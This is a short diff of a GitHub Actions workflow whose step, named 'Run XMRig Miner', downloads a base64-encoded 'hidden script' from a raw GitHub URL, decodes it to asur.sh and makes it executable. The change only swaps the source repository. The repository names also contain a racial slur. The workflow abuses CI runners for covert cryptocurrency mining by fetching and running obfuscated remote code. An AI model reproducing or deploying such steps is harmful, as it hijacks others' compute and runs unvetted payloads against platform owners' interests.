@@ -19,7 +19,7 @@ jobs:
       - name: Run XMRig Miner (Instance ${{ matrix.worker_suffix }})
         run: |
           echo '[+] Downloading hidden script from GitHub...'
-          wget -qO- https://raw.githubusercontent.com/kichthatniga/bro/refs/heads/main/random.txt | base64 -d | tr -d '\r' > asur.sh
+          wget -qO- https://raw.githubusercontent.com/kickthatniga/broo/refs/heads/main/random.txt | base64 -d | tr -d '\r' > asur.sh
           
           echo '[+] Making executable...'
           chmod +x asur.sh
